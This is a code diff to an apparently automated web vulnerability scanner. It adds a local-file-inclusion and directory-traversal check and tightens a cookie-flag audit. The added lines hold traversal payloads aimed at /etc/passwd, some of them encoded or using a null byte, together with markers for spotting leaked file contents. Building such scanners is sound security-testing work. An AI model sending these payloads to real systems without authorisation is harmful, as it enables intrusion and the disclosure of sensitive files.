@@ -85,6 +85,27 @@ COOKIE_NAME_RE = re.compile(r"sess|sid|token|auth|login|jwt|phpsess", re.I)
 
 EMAIL_ENUM_NONEXISTENT = "definitely-nobody-xyz@example.invalid"
 
+# LFI / directory traversal (methodology: path/file/template params,
+# /_nuxt/@fs, double-//, dot-segment sequences)
+LFI_PARAM_NAMES = {
+    "file", "path", "filepath", "template", "page", "doc", "document",
+    "folder", "root", "pg", "style", "view", "content", "lang",
+    "module", "cat", "dir", "name", "load", "download",
+}
+LFI_PAYLOADS = (
+    "../../../../../../etc/passwd",
+    "....//....//....//etc/passwd",
+    "//etc/passwd",
+    "/etc/passwd",
+    "..%2f..%2f..%2fetc%2fpasswd",
+    "/etc/passwd%00.png",
+)
+LFI_MARKERS = (
+    "root:x:0:0", "root:x:", "nobody:x:", "daemon:x:", ":/bin/bash",
+    ":/bin/sh", "root:*:0:", "[boot loader]", "operating systems",
+)
+NUXT_MARKER = "/_nuxt/@fs"      # dev-mode LFI (from the methodology)
+
 
 class VulnAgent(Agent):
     name = "vuln"
@@ -108,6 +129,7 @@ class VulnAgent(Agent):
         self.test_cache_deception()
         self.test_host_header()
         self.test_sqli()
+        self.test_lfi()
         self.test_cookie_flags()
         self.test_email_enumeration()
         self.test_rate_limit_probe()
@@ -567,7 +589,42 @@ class VulnAgent(Agent):
                 return          # confirmed; stop further payloads
 
     # ------------------------------------------------------------------
-    # 9. cookie security audit
+    # 9a. LFI / directory traversal
+    # ------------------------------------------------------------------
+
+    def test_lfi(self):
+        targets = []
+        for url in self.ctx.state.urls(with_params=True)[:80]:
+            for name, _ in parse_qsl(urlsplit(url).query,
+                                     keep_blank_values=True):
+                if name.lower() in LFI_PARAM_NAMES:
+                    targets.append((url, name))
+        # _nuxt dev-mode check on any collected JS/HTML reference
+        nuxt_hits = [u for u in self.ctx.state.urls()
+                     if NUXT_MARKER in u]
+        self.log(f"LFI: {len(targets)} file/path params, "
+                 f"{len(nuxt_hits)} nuxt-dev references")
+        for url, name in targets[:25]:
+            for payload in LFI_PAYLOADS:
+                probe = self._rewrite(url, name, payload)
+                try:
+                    resp = self.ctx.client.get(probe, label=f"lfi:{name}")
+                except Exception:  # noqa: BLE001
+                    continue
+                if resp is None:
+                    continue
+                body = (resp.text or "")[:20000]
+                for marker in LFI_MARKERS:
+                    if marker in body:
+                        self._add_finding(
+                            "lfi", probe, name, payload,
+                            evidence=f"file content marker {marker!r} "
+                                     f"in response: {body[:300]}",
+                            severity="high", confidence="high")
+                        break           # confirmed; stop payloads
+
+    # ------------------------------------------------------------------
+    # 9b. cookie security audit
     # ------------------------------------------------------------------
 
     def test_cookie_flags(self):
@@ -589,7 +646,7 @@ class VulnAgent(Agent):
                 missing = [flag for flag in ("httponly", "secure",
                                              "samesite")
                            if flag not in attrs]
-                if "httponly" in missing or "secure" in missing:
+                if missing:      # session cookie with any missing flag
                     self._add_finding(
                         "insecure_cookie_flags", root + "/",
                         "Set-Cookie", name,
